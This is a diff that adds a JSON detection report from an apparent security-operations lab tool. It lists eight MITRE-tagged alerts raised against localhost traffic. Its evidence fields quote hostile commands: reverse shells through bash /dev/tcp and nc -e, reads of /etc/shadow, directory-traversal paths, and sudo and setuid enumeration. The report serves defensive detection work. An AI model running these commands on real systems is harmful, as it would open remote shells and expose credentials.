@@ -1,0 +1,173 @@
+{
+  "tool": "soc-lab-detector",
+  "events_file": "logs/lab-target.jsonl",
+  "rules_file": "detector/rules.json",
+  "events_analyzed": 136,
+  "summary": {
+    "total": 8,
+    "by_severity": {
+      "critical": 1,
+      "high": 3,
+      "medium": 3,
+      "low": 1
+    },
+    "by_mitre": {
+      "T1003": 1,
+      "T1041": 1,
+      "T1059": 1,
+      "T1078": 1,
+      "T1110": 1,
+      "T1190": 1,
+      "T1548": 1,
+      "T1595": 1
+    }
+  },
+  "alerts": [
+    {
+      "rule_id": "100104",
+      "rule": "Reverse shell command submitted",
+      "level": 13,
+      "severity": "critical",
+      "mitre": "T1059",
+      "source_ip": "127.0.0.1",
+      "count": 4,
+      "first_seen": "2026-12-30T18:18:48",
+      "last_seen": "2026-12-30T18:19:22",
+      "description": "A command that opens an interactive shell back to a remote host.",
+      "evidence": [
+        "2026-12-30T18:18:48 shell_command /shell cmd=bash -i >& /dev/tcp/127.0.0.1/4444 0>&1",
+        "2026-12-30T18:18:48 shell_command /shell cmd=nc -e /bin/sh 127.0.0.1 4444",
+        "2026-12-30T18:19:22 shell_command /shell cmd=bash -i >& /dev/tcp/127.0.0.1/4444 0>&1",
+        "2026-12-30T18:19:22 shell_command /shell cmd=nc -e /bin/sh 127.0.0.1 4444"
+      ]
+    },
+    {
+      "rule_id": "100101",
+      "rule": "Successful login after a burst of failures",
+      "level": 12,
+      "severity": "high",
+      "mitre": "T1078",
+      "source_ip": "127.0.0.1",
+      "count": 4,
+      "first_seen": "2026-12-30T18:18:48",
+      "last_seen": "2026-12-30T18:19:22",
+      "description": "A valid session started from a source that had just been failing authentication, the signature of a successful password guess.",
+      "evidence": [
+        "2026-12-30T18:18:48 login_attempt /login user=admin success=True",
+        "2026-12-30T18:18:48 login_attempt /login user=root success=True",
+        "2026-12-30T18:19:22 login_attempt /login user=admin success=True",
+        "2026-12-30T18:19:22 login_attempt /login user=root success=True"
+      ]
+    },
+    {
+      "rule_id": "100106",
+      "rule": "Credential store read attempt",
+      "level": 12,
+      "severity": "high",
+      "mitre": "T1003",
+      "source_ip": "127.0.0.1",
+      "count": 2,
+      "first_seen": "2026-12-30T18:18:48",
+      "last_seen": "2026-12-30T18:19:22",
+      "description": "An attempt to read a file that stores credentials.",
+      "evidence": [
+        "2026-12-30T18:18:48 shell_command /shell cmd=cat /etc/shadow",
+        "2026-12-30T18:19:22 shell_command /shell cmd=cat /etc/shadow"
+      ]
+    },
+    {
+      "rule_id": "100107",
+      "rule": "Large upload, possible data exfiltration",
+      "level": 11,
+      "severity": "high",
+      "mitre": "T1041",
+      "source_ip": "127.0.0.1",
+      "count": 6,
+      "first_seen": "2026-12-30T18:18:49",
+      "last_seen": "2026-12-30T18:19:23",
+      "description": "An upload larger than one megabyte from a client that is not a known backup agent.",
+      "evidence": [
+        "2026-12-30T18:18:49 upload /upload bytes=4194304",
+        "2026-12-30T18:18:49 upload /upload bytes=4194304",
+        "2026-12-30T18:18:49 upload /upload bytes=4194304",
+        "2026-12-30T18:19:22 upload /upload bytes=4194304",
+        "2026-12-30T18:19:23 upload /upload bytes=4194304"
+      ]
+    },
+    {
+      "rule_id": "100100",
+      "rule": "Repeated failed logins from one source",
+      "level": 10,
+      "severity": "medium",
+      "mitre": "T1110",
+      "source_ip": "127.0.0.1",
+      "count": 66,
+      "first_seen": "2026-12-30T18:18:48",
+      "last_seen": "2026-12-30T18:19:22",
+      "description": "Five or more failed authentication attempts from the same source inside the window.",
+      "evidence": [
+        "2026-12-30T18:18:48 login_attempt /login user=admin success=False",
+        "2026-12-30T18:18:48 login_attempt /login user=admin success=False",
+        "2026-12-30T18:18:48 login_attempt /login user=admin success=False",
+        "2026-12-30T18:18:48 login_attempt /login user=admin success=False",
+        "2026-12-30T18:18:48 login_attempt /login user=admin success=False"
+      ]
+    },
+    {
+      "rule_id": "100103",
+      "rule": "Directory traversal attempt",
+      "level": 10,
+      "severity": "medium",
+      "mitre": "T1190",
+      "source_ip": "127.0.0.1",
+      "count": 4,
+      "first_seen": "2026-12-30T18:19:04",
+      "last_seen": "2026-12-30T18:19:22",
+      "description": "A request path that walks up the directory tree to reach files outside the web root.",
+      "evidence": [
+        "2026-12-30T18:19:04 http_request /../../etc/passwd",
+        "2026-12-30T18:19:04 http_request /static/../../../../etc/shadow",
+        "2026-12-30T18:19:22 http_request /../../etc/passwd",
+        "2026-12-30T18:19:22 http_request /static/../../../../etc/shadow"
+      ]
+    },
+    {
+      "rule_id": "100105",
+      "rule": "Privilege escalation reconnaissance",
+      "level": 9,
+      "severity": "medium",
+      "mitre": "T1548",
+      "source_ip": "127.0.0.1",
+      "count": 8,
+      "first_seen": "2026-12-30T18:18:48",
+      "last_seen": "2026-12-30T18:19:22",
+      "description": "Commands that enumerate sudo rights, setuid binaries, cron entries or the shadow file.",
+      "evidence": [
+        "2026-12-30T18:18:48 shell_command /shell cmd=sudo -l",
+        "2026-12-30T18:18:48 shell_command /shell cmd=find / -perm -4000 -type f 2>/dev/null",
+        "2026-12-30T18:18:48 shell_command /shell cmd=cat /etc/shadow",
+        "2026-12-30T18:18:48 shell_command /shell cmd=crontab -l",
+        "2026-12-30T18:19:22 shell_command /shell cmd=sudo -l"
+      ]
+    },
+    {
+      "rule_id": "100102",
+      "rule": "Web content scanning",
+      "level": 8,
+      "severity": "low",
+      "mitre": "T1595",
+      "source_ip": "127.0.0.1",
+      "count": 33,
+      "first_seen": "2026-12-30T18:18:48",
+      "last_seen": "2026-12-30T18:19:22",
+      "description": "A sequence of requests for administrative, backup and debug paths, the fingerprint of an automated scanner.",
+      "evidence": [
+        "2026-12-30T18:18:48 http_request /admin",
+        "2026-12-30T18:18:48 http_request /phpmyadmin",
+        "2026-12-30T18:18:48 http_request /.env",
+        "2026-12-30T18:18:48 http_request /wp-login.php",
+        "2026-12-30T18:18:48 http_request /server-status"
+      ]
+    }
+  ]
+}
